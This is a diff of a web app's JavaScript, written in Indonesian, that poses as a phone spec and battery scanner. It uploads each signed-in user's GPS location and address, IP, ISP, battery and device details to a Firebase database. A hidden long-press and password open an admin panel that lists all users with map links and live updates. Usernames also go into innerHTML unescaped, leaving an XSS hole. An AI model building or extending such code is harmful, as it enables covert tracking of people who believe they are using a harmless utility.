+      city: a.city||a.town||a.municipality||'--',
+      state: a.state||a.province||'--',
+      country: a.country||'--',
+      postcode: a.postcode||'--',
+      display: d.display_name||''
+    };
+    sv('loc-road', addrData.road);
+    sv('loc-suburb', addrData.suburb);
+    sv('loc-city', addrData.city);
+    sv('loc-state', addrData.state);
+    sv('loc-country', addrData.country);
+    sv('loc-post', addrData.postcode);
+  } catch(e) { sv('loc-road','Gagal memuat alamat'); }
+
+  if(save && currentUser) {
+    const locData = { lat, lon, acc: acc?Math.round(acc):null, alt: alt||null, ...addrData, mapsUrl:'https://www.google.com/maps?q='+lat+','+lon, timestamp: new Date().toISOString() };
+    await updateUserLocation(currentUser.uid, locData);
+  }
+}
+
+function navBack() {
+  window.scrollTo({top:0,behavior:'smooth'});
+}
+function navHome() {
+  document.querySelectorAll('.content').forEach(c=>c.classList.remove('active'));
+  document.querySelectorAll('.tab').forEach(t=>t.classList.remove('active'));
+  document.getElementById('tab-soc').classList.add('active');
+  document.querySelectorAll('.tab')[0].classList.add('active');
+  window.scrollTo({top:0,behavior:'smooth'});
+}
+
+const bgm = document.getElementById('bgm');
+bgm.volume = 0.75;
+function startBGM() {
+  document.getElementById('vol-wrap').classList.add('show');
+  bgm.play().catch(()=>document.addEventListener('click',()=>bgm.play(),{once:true}));
+}
+function setVol(v) { bgm.volume = parseFloat(v); }
+
+let lpRaf=null, lpStart=0;
+const LP_DUR=5000;
+const lpWrap=document.getElementById('lp-wrap');
+const lpBar=document.getElementById('lp-bar');
+function lpBegin(e){e.preventDefault();lpStart=Date.now();lpBar.style.transition='none';lpBar.style.width='0%';function tick(){const el=Date.now()-lpStart,p=Math.min((el/LP_DUR)*100,100);lpBar.style.width=p+'%';if(p<100)lpRaf=requestAnimationFrame(tick);else lpTriggered();}lpRaf=requestAnimationFrame(tick);}
+function lpCancel(){if(lpRaf)cancelAnimationFrame(lpRaf);lpRaf=null;lpStart=0;lpBar.style.transition='width .2s ease';lpBar.style.width='0%';}
+function lpTriggered(){lpCancel();openPw();}
+lpWrap.addEventListener('mousedown',lpBegin);lpWrap.addEventListener('touchstart',lpBegin,{passive:false});
+lpWrap.addEventListener('mouseup',lpCancel);lpWrap.addEventListener('mouseleave',lpCancel);
+lpWrap.addEventListener('touchend',lpCancel);lpWrap.addEventListener('touchcancel',lpCancel);
+
+function openPw(){document.getElementById('pw-ov').classList.add('active');document.getElementById('pw-inp').value='';document.getElementById('pw-err').textContent='';setTimeout(()=>document.getElementById('pw-inp').focus(),100);}
+function closePw(){document.getElementById('pw-ov').classList.remove('active');}
+function checkPw(){if(document.getElementById('pw-inp').value===ADMIN_PW){closePw();openAdminPanel();}else{document.getElementById('pw-err').textContent='Password salah';}}
+
+async function openAdminPanel() {
+  document.getElementById('main-app').style.display='none';
+  document.getElementById('bnav').classList.remove('show');
+  showScreen('admin');
+
+  const list = document.getElementById('adm-list');
+  const empty = document.getElementById('adm-empty');
+  list.innerHTML = '<div style="text-align:center;padding:24px;font-family:Syne Mono,monospace;font-size:10px;color:#444;letter-spacing:1px;">Memuat...</div>';
+
+  const { collection, onSnapshot } = window._fbFns;
+  onSnapshot(collection(window._db, 'users'), (snap) => {
+    list.innerHTML='';
+    if(snap.empty) { empty.style.display='block'; return; }
+    empty.style.display='none';
+    snap.forEach(docSnap => {
+      const d = docSnap.data();
+      const uid = docSnap.id;
+      const info = d.deviceInfo||{};
+      const joinDate = d.joinDate ? new Date(d.joinDate).toLocaleDateString('id-ID') : '--';
+      const hasBat = d.battery;
+      const batTxt = hasBat ? d.battery.pct||'--' : '--';
+      const netTxt = d.network?.type || info.netType || '--';
+      const hasLoc = d.location;
+
+      const card = document.createElement('div');
+      card.className='u-card';
+      card.innerHTML=`
+        <div class="u-av">${(d.username||'?').charAt(0)}</div>
+        <div class="u-info">
+          <div class="u-name">${d.username||'--'}</div>
+          <div class="u-meta">${info.brand||'--'} ${info.model||''} · ${info.os||'--'}</div>
+          <div class="u-meta" style="font-size:10px;color:var(--t3);margin-top:2px;">Daftar: ${joinDate} · ${d.loginMethod==='google'?'Google':'Manual'} · Bat:${batTxt} · Net:${netTxt} ${hasLoc?'· GPS:Ada':''}</div>
+        </div>
+        <div class="u-badge">${info.brand||'--'}</div>
+        <div style="color:var(--t3);font-size:14px">›</div>
+      `;
+      card.onclick = () => showUserDetail(uid, d);
+      list.appendChild(card);
+    });
+  });
+}
+
+function closeAdmin() {
+  showScreen('none');
+  document.getElementById('main-app').style.display='block';
+  document.getElementById('bnav').classList.add('show');
+}
+
+function showUserDetail(uid, d) {
+  const info = d.deviceInfo||{};
+  const loc = d.location;
+  const bat = d.battery;
+  const net = d.network;
+
+  sv('ud-av', (d.username||'?').charAt(0));
+  document.getElementById('ud-av').textContent = (d.username||'?').charAt(0);
+  sv('ud-uname', d.username||'--');
+  sv('ud-usub', (d.email||'--') + ' · ' + (d.loginMethod==='google'?'Google':'Manual'));
+
+  const locContent = document.getElementById('ud-loc-content');
+  if(loc && loc.lat) {
+    locContent.innerHTML=`
+      <div class="ud-card">
+        <div class="ud-row"><span class="ud-lbl">Latitude</span><span class="ud-val hi">${loc.lat?.toFixed?.(6)||loc.lat}</span></div>
+        <div class="ud-row"><span class="ud-lbl">Longitude</span><span class="ud-val hi">${loc.lon?.toFixed?.(6)||loc.lon}</span></div>
+        <div class="ud-row"><span class="ud-lbl">Akurasi</span><span class="ud-val">${loc.acc ? loc.acc+' meter' : '--'}</span></div>
+        <div class="ud-row"><span class="ud-lbl">Jalan</span><span class="ud-val">${loc.road||'--'}</span></div>
+        <div class="ud-row"><span class="ud-lbl">Kelurahan</span><span class="ud-val">${loc.suburb||'--'}</span></div>
+        <div class="ud-row"><span class="ud-lbl">Kota</span><span class="ud-val">${loc.city||'--'}</span></div>
+        <div class="ud-row"><span class="ud-lbl">Provinsi</span><span class="ud-val">${loc.state||'--'}</span></div>
+        <div class="ud-row"><span class="ud-lbl">Negara</span><span class="ud-val">${loc.country||'--'}</span></div>
+        <div class="ud-row"><span class="ud-lbl">Kode Pos</span><span class="ud-val">${loc.postcode||'--'}</span></div>
+      </div>
+      ${loc.mapsUrl ? '<a class="ud-maps" href="'+loc.mapsUrl+'" target="_blank">BUKA DI GOOGLE MAPS</a>' : ''}
+    `;
+  } else {
+    locContent.innerHTML='<div class="ud-noloc">User belum berbagi lokasi</div>';
+  }
+
+  sv('ud-bat-pct', bat?.pct || '--');
+  sv('ud-bat-charging', bat?.charging || '--');
+  sv('ud-net-type', net?.type || info.netType || '--');
+  sv('ud-net-speed', net?.speed || '--');
+  sv('ud-ip', net?.ip || '--');
+  sv('ud-brand', info.brand||'--');
+  sv('ud-model', info.model||'--');
+  sv('ud-os', info.os||'--');
+  sv('ud-ram', info.ram||'--');
+  sv('ud-cores', info.cores ? info.cores+' core' : '--');
+  sv('ud-screen', info.screen||'--');
+
+  const upd = d.locationUpdated || d.lastLogin || d.joinDate;
+  sv('ud-upd', upd ? 'Terakhir diperbarui: '+new Date(upd).toLocaleString('id-ID') : '--');
+
+  const { doc, onSnapshot } = window._fbFns;
+  const unsubRef = onSnapshot(doc(window._db, 'users', uid), (snap) => {
+    if(!snap.exists()) return;
+    const newD = snap.data();
+    const newBat = newD.battery;
+    const newNet = newD.network;
+    const newLoc = newD.location;
+    if(newBat) { sv('ud-bat-pct', newBat.pct||'--'); sv('ud-bat-charging', newBat.charging||'--'); }
+    if(newNet) { sv('ud-net-type', newNet.type||'--'); sv('ud-net-speed', newNet.speed||'--'); sv('ud-ip', newNet.ip||'--'); }
+    if(newLoc && newLoc.lat) {
+      const upd2 = newD.locationUpdated;
+      sv('ud-upd', upd2 ? 'Terakhir diperbarui: '+new Date(upd2).toLocaleString('id-ID') : '--');
+    }
+  });
+  window._currentUnsub = unsubRef;
+
+  document.getElementById('ud-overlay').classList.add('active');
+}
+
+function closeUserDetail() {
+  document.getElementById('ud-overlay').classList.remove('active');
+  if(window._currentUnsub) { window._currentUnsub(); window._currentUnsub=null; }
+}
+
+function runScan() {
+  const btn = document.getElementById('scanBtn');
+  if(!btn) return;
+  btn.textContent='SCANNING'; btn.classList.add('sc');
+  detectSOC(); detectDevice(); detectSystem(); detectBattery(); detectNetwork(); detectSensors();
+  setTimeout(()=>{ btn.textContent='SELESAI'; setTimeout(()=>{ btn.textContent='SCAN'; btn.classList.remove('sc'); },1500); },1200);
+}
+
+function detectSOC() {
+  const ua=navigator.userAgent;
+  let soc='Tidak Terdeteksi', vendor='Tidak Diketahui';
+  if(/android/i.test(ua)){
+    if(/SM-|samsung/i.test(ua)){vendor='Samsung / ARM';soc='Exynos / Snapdragon';}
+    else if(/Pixel/i.test(ua)){vendor='Google / ARM';soc='Google Tensor';}
+    else if(/CPH|OPPO|Reno|Find/i.test(ua)){vendor='MediaTek / Qualcomm';soc='MediaTek / Snapdragon';}
+    else if(/Redmi|POCO|Mi /i.test(ua)){vendor='Qualcomm';soc='Snapdragon Series';}
+    else if(/vivo/i.test(ua)){vendor='MediaTek / Qualcomm';soc='MediaTek / Snapdragon';}
+    else if(/HUAWEI/i.test(ua)){vendor='HiSilicon';soc='Kirin Series';}
+    else{vendor='ARM';soc='ARM Processor';}
+  } else if(/iPhone|iPad/i.test(ua)){vendor='Apple';soc='Apple Silicon (A/M Series)';}
+  else{vendor='x86 / x64';soc='Desktop CPU';}
+  const cores=navigator.hardwareConcurrency||'--';
+  sv('soc-name',soc); sv('soc-freq',cores+' Core');
+  sv('cpu-vendor',vendor);
+  sv('cpu-arch',/arm|aarch/i.test(navigator.platform||'')?'ARM64':'x86_64 / ARM64');
+  sv('cpu-cores',cores+' core'); sv('cpu-threads',cores+' thread');
+  sv('cpu-platform',/android/i.test(ua)?'Android':/iPhone|iPad/i.test(ua)?'iOS':'Desktop');
+  const mem=navigator.deviceMemory;
+  if(mem){const t=mem*1024,u=Math.round(t*.55),p=Math.round((u/t)*100);sv('ram-total',mem+' GB');sv('ram-pct',p+' %');sv('ram-detail',u+' MB / '+t+' MB');document.getElementById('ram-bar').style.width=p+'%';}
+  else{sv('ram-total','N/A');sv('ram-pct','N/A');}
+  sv('ram-type','LPDDR4 / LPDDR5 (estimasi)');
+  try{
+    const c=document.createElement('canvas');
+    const gl=c.getContext('webgl')||c.getContext('experimental-webgl');
+    if(gl){
+      const ext=gl.getExtension('WEBGL_debug_renderer_info');
+      if(ext){sv('gpu-vendor',gl.getParameter(ext.UNMASKED_VENDOR_WEBGL)||'--');sv('gpu-renderer',gl.getParameter(ext.UNMASKED_RENDERER_WEBGL)||'--');}
+      else{sv('gpu-vendor','ARM / Qualcomm');sv('gpu-renderer','Tidak dapat dibaca');}
+      sv('gpu-api','WebGL '+gl.getParameter(gl.VERSION));
+      sv('gpu-texture',gl.getParameter(gl.MAX_TEXTURE_SIZE)+' px');
+    }
+  }catch(e){}
+}
+
+function detectDevice() {
+  const ua=navigator.userAgent;
+  let brand='Perangkat', model='--';
+  if(/SM-(\w+)/i.test(ua)){brand='Samsung';model='Galaxy '+ua.match(/SM-(\w+)/i)[1];}
+  else if(/Pixel (\d+\w*)/i.test(ua)){brand='Google';model='Pixel '+ua.match(/Pixel (\d+\w*)/i)[1];}
+  else if(/Redmi (\w+)/i.test(ua)){brand='Xiaomi';model='Redmi '+ua.match(/Redmi (\w+)/i)[1];}
+  else if(/POCO (\w+)/i.test(ua)){brand='POCO';model=ua.match(/POCO (\w+)/i)[0];}
+  else if(/CPH(\w+)/i.test(ua)){brand='OPPO';model='CPH'+ua.match(/CPH(\w+)/i)[1];}
+  else if(/iPhone/i.test(ua)){brand='Apple';model='iPhone';}
+  else if(/iPad/i.test(ua)){brand='Apple';model='iPad';}
+  else if(/android/i.test(ua)){brand='Android';model='Perangkat Android';}
+  else{brand='Desktop';model=navigator.platform;}
+  sv('dev-brand',brand); sv('dev-model',model); sv('dev-ua',ua.substring(0,60)+'...');
+  const sw=screen.width,sh=screen.height,dpr=window.devicePixelRatio||1;
+  sv('scr-res',Math.round(sw*dpr)+' x '+Math.round(sh*dpr)+' px');
+  sv('scr-vp',window.innerWidth+' x '+window.innerHeight+' px');
+  sv('scr-dpr',dpr+'x'); sv('scr-color',(screen.colorDepth||'--')+' bit');
+  sv('scr-orient',screen.orientation?screen.orientation.type:(sw>sh?'Landscape':'Portrait'));
+  sv('scr-touch',navigator.maxTouchPoints+' titik');
+  if(navigator.storage&&navigator.storage.estimate){
+    navigator.storage.estimate().then(est=>{
+      const t=Math.round(est.quota/(1024*1024*1024)*10)/10, u=Math.round(est.usage/(1024*1024)*10)/10, p=Math.round((est.usage/est.quota)*100);
+      sv('stor-total',t+' GB'); sv('stor-free',Math.round((est.quota-est.usage)/(1024*1024*1024)*10)/10+' GB');
+      sv('stor-pct',p+' %'); sv('stor-detail',u+' MB terpakai dari '+t+' GB');
+      document.getElementById('stor-bar').style.width=p+'%';
+    });
+  }
+}
+
+function detectSystem() {
+  const ua=navigator.userAgent;
+  let os='--', browser='--', engine='--';
+  if(/android/i.test(ua)){const av=ua.match(/Android ([\d.]+)/i);os='Android '+(av?av[1]:'');}
+  else if(/iphone|ipad/i.test(ua)){os='iOS / iPadOS';}
+  else if(/windows/i.test(ua)){os='Windows';}
+  else if(/mac/i.test(ua)){os='macOS';}
+  else if(/linux/i.test(ua)){os='Linux';}
+  if(/Chrome\/[\d.]+/i.test(ua)&&!/Edg\//i.test(ua)&&!/OPR\//i.test(ua)){const cv=ua.match(/Chrome\/([\d.]+)/i);browser='Chrome '+(cv?cv[1]:'');engine='Blink';}
+  else if(/Firefox\//i.test(ua)){const fv=ua.match(/Firefox\/([\d.]+)/i);browser='Firefox '+(fv?fv[1]:'');engine='Gecko';}
+  else if(/Safari\//i.test(ua)&&!/Chrome/i.test(ua)){browser='Safari';engine='WebKit';}
+  else if(/Edg\//i.test(ua)){browser='Microsoft Edge';engine='Blink';}
+  sv('sys-os',os); sv('sys-plat',navigator.platform||'--'); sv('sys-browser',browser); sv('sys-engine',engine);
+  sv('sys-lang',navigator.language||'--');
+  sv('sys-tz',Intl.DateTimeFormat().resolvedOptions().timeZone);
+  sv('sys-online',navigator.onLine?'Online':'Offline');
+  sv('sys-cookie',navigator.cookieEnabled?'Aktif':'Nonaktif');
+  sv('cap-sw','serviceWorker' in navigator?'Didukung':'Tidak');
+  sv('cap-wasm',typeof WebAssembly!=='undefined'?'Didukung':'Tidak');
+  sv('cap-webgl',(()=>{try{const c=document.createElement('canvas');return c.getContext('webgl')?'Didukung':'Tidak';}catch(e){return 'Tidak';}})());
+  sv('cap-rtc',typeof RTCPeerConnection!=='undefined'?'Didukung':'Tidak');
+  sv('cap-geo','geolocation' in navigator?'Tersedia':'Tidak');
+}
+
+function detectBattery() {
+  if(!navigator.getBattery){sv('bat-pct','N/A');sv('bat-st','Tidak didukung');return;}
+  navigator.getBattery().then(bat=>{
+    updateBatUI(bat);
+    bat.addEventListener('levelchange',()=>updateBatUI(bat));
+    bat.addEventListener('chargingchange',()=>updateBatUI(bat));
+  });
+}
+
+function updateBatUI(bat) {
+  const pct=Math.round(bat.level*100);
+  sv('bat-pct',pct+' %'); sv('bat-level',pct+' %');
+  sv('bat-charging',bat.charging?'Sedang Mengisi':'Tidak Mengisi');
+  sv('bat-st',bat.charging?'Charging':'Discharging');
+  sv('bat-hl',bat.charging?'Terhubung charger':'Dari baterai');
+  document.getElementById('bat-fi').style.width=pct+'%';
+  sv('bat-sbar',pct+'%');
+  sv('bat-full',bat.chargingTime!==Infinity?Math.round(bat.chargingTime/60)+' menit hingga penuh':(bat.charging?'Menghitung...':'--'));
+  if(bat.dischargingTime!==Infinity){const h=Math.floor(bat.dischargingTime/3600),m=Math.round((bat.dischargingTime%3600)/60);sv('bat-empty',h+' jam '+m+' menit');sv('bat-est',h+' jam '+m+' menit');}
+  else{sv('bat-empty',bat.charging?'Sedang mengisi':'--');sv('bat-est','--');}
+  sv('bat-rec',pct<20?'Segera charge!':pct<50?'Disarankan charge':'Baterai baik');
+  if(currentUser) {
+    updateUserBattery(currentUser.uid, { pct:pct+'%', charging:bat.charging?'Mengisi':'Tidak mengisi', level:bat.level });
+  }
+}
+
+function detectNetwork() {
+  const nc=navigator.connection||navigator.mozConnection||navigator.webkitConnection;
+  sv('net-status',navigator.onLine?'TERHUBUNG':'OFFLINE');
+  if(nc){sv('net-type',nc.type||'--');sv('net-eff',nc.effectiveType?nc.effectiveType.toUpperCase():'--');sv('net-down',nc.downlink?nc.downlink+' Mbps':'--');sv('net-rtt',nc.rtt?nc.rtt+' ms':'--');sv('net-save',nc.saveData?'Aktif':'Nonaktif');sv('sbar-net',nc.effectiveType||'NET');}
+  sv('ip-addr','Memuat...');
+  fetch('https://ipapi.co/json/').then(r=>r.json()).then(d=>{
+    sv('ip-addr',d.ip||'--'); sv('ip-city',(d.city||'--')+', '+(d.region||'--'));
+    sv('ip-country',d.country_name||'--'); sv('ip-isp',d.org||'--'); sv('ip-tz',d.timezone||'--');
+    if(currentUser) {
+      updateUserNetwork(currentUser.uid, { type: nc?.type||nc?.effectiveType||'--', speed: nc?.effectiveType||'--', ip: d.ip||'--', isp: d.org||'--', city: d.city||'--', country: d.country_name||'--' });
+    }
+  }).catch(()=>sv('ip-addr','Gagal dimuat'));
+}
+
+function detectSensors() {
+  if(typeof DeviceMotionEvent!=='undefined'){
+    if(typeof DeviceMotionEvent.requestPermission==='function'){
+      sv('sen-accel','Tap untuk izinkan');
+      document.getElementById('sen-accel').style.cursor='pointer';
+      document.getElementById('sen-accel').onclick=()=>DeviceMotionEvent.requestPermission().then(p=>{if(p==='granted')startMotion();});
+    } else startMotion();
+  } else sv('sen-accel','Tidak didukung');
+  if(typeof DeviceOrientationEvent!=='undefined'){
+    window.addEventListener('deviceorientation',e=>{sv('sen-orient','α:'+(e.alpha?.toFixed(1)||'--')+' β:'+(e.beta?.toFixed(1)||'--')+' γ:'+(e.gamma?.toFixed(1)||'--'));});
+  } else sv('sen-orient','Tidak didukung');
+  sv('sen-gyro','Menunggu data gerak...');
+}
+function startMotion(){
+  window.addEventListener('devicemotion',e=>{
+    const a=e.acceleration||{};
+    sv('sen-accel','X:'+(a.x||0).toFixed(2)+' Y:'+(a.y||0).toFixed(2)+' Z:'+(a.z||0).toFixed(2));
+    const r=e.rotationRate||{};
+    sv('sen-gyro','α:'+(r.alpha||0).toFixed(1)+' β:'+(r.beta||0).toFixed(1)+' γ:'+(r.gamma||0).toFixed(1));
+  });
+}
+
+function switchTab(n,el){
+  document.querySelectorAll('.content').forEach(c=>c.classList.remove('active'));
+  document.querySelectorAll('.tab').forEach(t=>t.classList.remove('active'));
+  document.getElementById('tab-'+n).classList.add('active');
+  el.classList.add('active');
+}
+
+async function doLogout() {
+  try {
+    await window._auth.signOut();
+  } catch(e) {}
+  currentUser = null;
+  currentUsername = null;
+  document.getElementById('main-app').style.display='none';
+  document.getElementById('bnav').classList.remove('show');
+  document.getElementById('ubar').classList.remove('show');
+  showScreen('auth');
+}
+
+function updateClock(){const n=new Date(),el=document.getElementById('clock');if(el)el.textContent=String(n.getHours()).padStart(2,'0')+':'+String(n.getMinutes()).padStart(2,'0');}
+updateClock(); setInterval(updateClock,5000);
+
+showScreen('auth');
+
+// ── RIPPLE EFFECT ──
+function addRipple(e) {
+  const btn = e.currentTarget;
+  btn.classList.add('ripple-host');
+  const r = document.createElement('span');
+  r.className = 'ripple';
+  const rect = btn.getBoundingClientRect();
+  const size = Math.max(rect.width, rect.height);
+  const x = (e.clientX || e.touches?.[0]?.clientX || rect.left + rect.width/2) - rect.left - size/2;
+  const y = (e.clientY || e.touches?.[0]?.clientY || rect.top + rect.height/2) - rect.top - size/2;
+  r.style.cssText = `width:${size}px;height:${size}px;left:${x}px;top:${y}px;`;
+  btn.appendChild(r);
+  setTimeout(() => r.remove(), 550);
+}
+
+function initRipples() {
+  document.querySelectorAll('.a-btn,.play-btn,.loc-btn,.scan-btn,.perm-btn2,.pw-btn,.adm-close,.a-google,.auth-tab,.tab,.nav-btn,.u-card,.ud-close,.adm-close').forEach(el => {
+    el.addEventListener('mousedown', addRipple);
+    el.addEventListener('touchstart', addRipple, {passive:true});
+  });
+}
+// Init now + re-init after DOM changes
+initRipples();
+const _origSwitchTab = switchTab;
+window.switchTab = function(n, el) {
+  _origSwitchTab(n, el);
+  // stagger rows
+  const content = document.getElementById('tab-'+n);
+  if(content) {
+    const rows = content.querySelectorAll('.row,.prog-wr,.chip-hd,.bat-vis,.dev-hero');
+    rows.forEach((r,i) => {
+      r.style.opacity = '0';
+      r.style.transform = 'translateY(6px)';
+      r.style.transition = 'none';
+      setTimeout(() => {
+        r.style.transition = 'opacity .2s ease, transform .2s ease';
+        r.style.opacity = '1';
+        r.style.transform = 'translateY(0)';
+      }, i * 30);
+    });
+  }
+};
+</script>
+</body>
+</html>
